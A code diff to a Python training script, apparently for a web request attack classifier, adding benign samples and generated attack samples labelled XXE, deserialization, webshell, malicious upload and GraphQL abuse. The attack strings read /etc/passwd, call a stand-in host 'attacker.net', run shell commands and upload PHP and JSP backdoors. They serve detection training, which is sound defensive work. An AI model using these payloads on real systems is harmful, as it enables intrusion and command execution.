@@ -249,12 +249,106 @@ def _generate_benign_http_samples(n: int, rng: random.Random) -> tuple[list[str]
                 q = rng.choice(queries).format(p=rng.randint(1, 500), l=rng.choice([10, 20, 50]), w=rng.choice(words), c=rng.choice(cats))
                 parts.append(f"QUERY={q}")
         else:
-            b = rng.choice(bodies).format(p=rng.randint(1, 999))
-            ct = "application/json" if b.startswith("{") else "application/x-www-form-urlencoded"
-            parts.append(f"HEADER_CONTENT-TYPE={ct}")
-            parts.append(f"BODY={b}")
+            mode = i % 10
+            if mode == 0:
+                parts[1] = f"PATH={rng.choice(['/api/notes', '/api/xml', '/api/xml/parse', '/api/orders'])}"
+                parts.append("HEADER_CONTENT-TYPE=application/xml")
+                parts.append(
+                    rng.choice([
+                        f"BODY=<order><item>{rng.choice(words)}</item><qty>{rng.randint(1, 9)}</qty></order>",
+                        f"BODY=<note><to>{rng.choice(words)}</to><from>team</from><body>Status update {rng.randint(1, 50)}</body></note>",
+                    ])
+                )
+            elif mode == 1:
+                parts[1] = f"PATH={rng.choice(['/graphql', '/api/graphql'])}"
+                parts.append("HEADER_CONTENT-TYPE=application/json")
+                parts.append(
+                    rng.choice([
+                        f'BODY={{"query":"{{ product(id: {rng.randint(1, 99)}) {{ name price }} }}"}}',
+                        f'BODY={{"query":"query GetProfile {{ user(id: {rng.randint(1, 999)}) {{ name email }} }}"}}',
+                        f'BODY={{"query":"query ListOrders {{ orders(limit: {rng.choice([5, 10, 20])}) {{ id total status }} }}"}}',
+                    ])
+                )
+            elif mode == 2:
+                parts[1] = f"PATH={rng.choice(['/api/upload', '/api/avatar', '/api/files/upload'])}"
+                parts.append("HEADER_CONTENT-TYPE=multipart/form-data")
+                ext = rng.choice(["png", "jpg", "pdf", "csv"])
+                ct_sub = {"png": "image/png", "jpg": "image/jpeg", "pdf": "application/pdf", "csv": "text/csv"}[ext]
+                parts.append(
+                    f'BODY=Content-Disposition: form-data; name="avatar"; filename="profile_{rng.randint(1, 99)}.{ext}"\r\nContent-Type: {ct_sub}'
+                )
+            else:
+                b = rng.choice(bodies).format(p=rng.randint(1, 999))
+                ct = "application/json" if b.startswith("{") else "application/x-www-form-urlencoded"
+                parts.append(f"HEADER_CONTENT-TYPE={ct}")
+                parts.append(f"BODY={b}")
         texts.append(_normalize_like_runtime("\n".join(parts)))
         labels.append("benign")
+    return texts, labels
+
+
+def _generate_extended_l7_samples(n_per_class: int, rng: random.Random) -> tuple[list[str], list[str]]:
+    texts: list[str] = []
+    labels: list[str] = []
+
+    xxe_bodies = [
+        '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe_{i} SYSTEM "file:///etc/passwd">]><user>&xxe_{i};</user>',
+        '<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % ext_{i} SYSTEM "http://evil-{i}.attacker.net/dtd.xml">%ext_{i};]><data>ok</data>',
+        '<?xml version="1.0"?><!DOCTYPE doc [<!ENTITY s_{i} SYSTEM "php://filter/convert.base64-encode/resource=cfg_{i}.php">]><doc>&s_{i};</doc>',
+    ]
+    deser_bodies = [
+        'payload=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3Rvcg==&id={i}',
+        'data=O:8:"Exploit{i}":1:{{s:3:"cmd";s:6:"whoami";}}',
+        'config=!!python/object/apply:os.system ["id && echo {i}"]',
+        '{{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start","Arg":"{i}"}}',
+    ]
+    webshell_reqs = [
+        ('GET', '/uploads/c99.php', 'cmd=whoami&n={i}', ''),
+        ('POST', '/images/wso.php', '', 'a=shell_exec($_POST["c"])&c=uname -a&id={i}'),
+        ('POST', '/api/shell.jsp', '', 'eval(base64_decode("c3lzdGVtKCdpZCcpOw=="))&seq={i}'),
+        ('GET', '/assets/b374k.php', 'cmd=cat+/etc/passwd&req={i}', ''),
+    ]
+    upload_bodies = [
+        'Content-Disposition: form-data; name="file"; filename="backdoor_{i}.php"\r\nContent-Type: application/x-php\r\n\r\n<?php system($_GET["c"]); ?>',
+        'Content-Disposition: form-data; name="upload"; filename="shell_{i}.jsp"\r\nContent-Type: text/plain\r\n\r\n<% Runtime.getRuntime().exec(request.getParameter("c")); %>',
+        'Content-Disposition: form-data; name="avatar"; filename="avatar_{i}.phtml"\r\nContent-Type: image/jpeg\r\n\r\nGIF89a<?php passthru($_REQUEST["cmd"]); ?>',
+        'Content-Disposition: form-data; name="doc"; filename="payload_{i}.aspx"\r\nContent-Type: application/octet-stream\r\n\r\n<%@ Page Language="C#" %>',
+    ]
+    graphql_bodies = [
+        '{{"query":"query IntrospectionQuery_{i} {{ __schema {{ types {{ name fields {{ name }} }} }} }}"}}',
+        '{{"query":"{{ __type(name: \\"User_{i}\\") {{ fields {{ name type {{ name }} }} }} }}"}}',
+        '{{"username":"guest_{i}","email":"u{i}@test.local","isAdmin":true,"role":"superadmin"}}',
+        '{{"query":"{{ a1:user(id:{i}){{email}} a2:user(id:{j}){{email}} a3:user(id:{k}){{email}} }}"}}',
+    ]
+
+    for i in range(n_per_class):
+        ep = rng.choice(["/api/xml", "/soap", "/import", "/parse"])
+        xb = rng.choice(xxe_bodies).format(i=i)
+        texts.append(_normalize_like_runtime(f"METHOD=POST PATH={ep} HEADER_CONTENT-TYPE=application/xml BODY={xb}"))
+        labels.append("xxe")
+
+        ep_d = rng.choice(["/api/state", "/restore", "/session/load", "/api/object"])
+        db = rng.choice(deser_bodies).format(i=i)
+        texts.append(_normalize_like_runtime(f"METHOD=POST PATH={ep_d} HEADER_CONTENT-TYPE=application/x-www-form-urlencoded BODY={db}"))
+        labels.append("deserialization")
+
+        m, p, q, b = rng.choice(webshell_reqs)
+        q_f = q.format(i=i) if q else ""
+        b_f = b.format(i=i) if b else ""
+        req = f"METHOD={m} PATH={p}" + (f" QUERY={q_f}" if q_f else "") + (f" BODY={b_f}" if b_f else "")
+        texts.append(_normalize_like_runtime(req))
+        labels.append("webshell_c2")
+
+        ep_u = rng.choice(["/api/upload", "/files/avatar", "/media/upload"])
+        ub = rng.choice(upload_bodies).format(i=i)
+        texts.append(_normalize_like_runtime(f"METHOD=POST PATH={ep_u} HEADER_CONTENT-TYPE=multipart/form-data BODY={ub}"))
+        labels.append("malicious_file_upload")
+
+        ep_g = rng.choice(["/graphql", "/api/graphql", "/api/v1/users/register"])
+        gb = rng.choice(graphql_bodies).format(i=i, j=i + 1, k=i + 2)
+        texts.append(_normalize_like_runtime(f"METHOD=POST PATH={ep_g} HEADER_CONTENT-TYPE=application/json BODY={gb}"))
+        labels.append("api_graphql_abuse")
+
     return texts, labels
 
 
@@ -263,10 +357,11 @@ def train() -> dict[str, Any]:
     t_clean, y_clean = _load_clean_payloads(rng)
     t_owasp, y_owasp = _load_owasp_crs_yaml()
     t_trav, y_trav = _generate_path_traversal_samples(160, rng)
-    t_benign, y_benign = _generate_benign_http_samples(3500, rng)
+    t_ext, y_ext = _generate_extended_l7_samples(180, rng)
+    t_benign, y_benign = _generate_benign_http_samples(3800, rng)
 
-    raw_texts = t_clean + t_owasp + t_trav + t_benign
-    raw_labels = y_clean + y_owasp + y_trav + y_benign
+    raw_texts = t_clean + t_owasp + t_trav + t_ext + t_benign
+    raw_labels = y_clean + y_owasp + y_trav + y_ext + y_benign
 
     # Conflict-free deduplication: if the same normalized text has both an attack label
     # and a benign label (from cross-rule OWASP negative tests), keep the attack label.
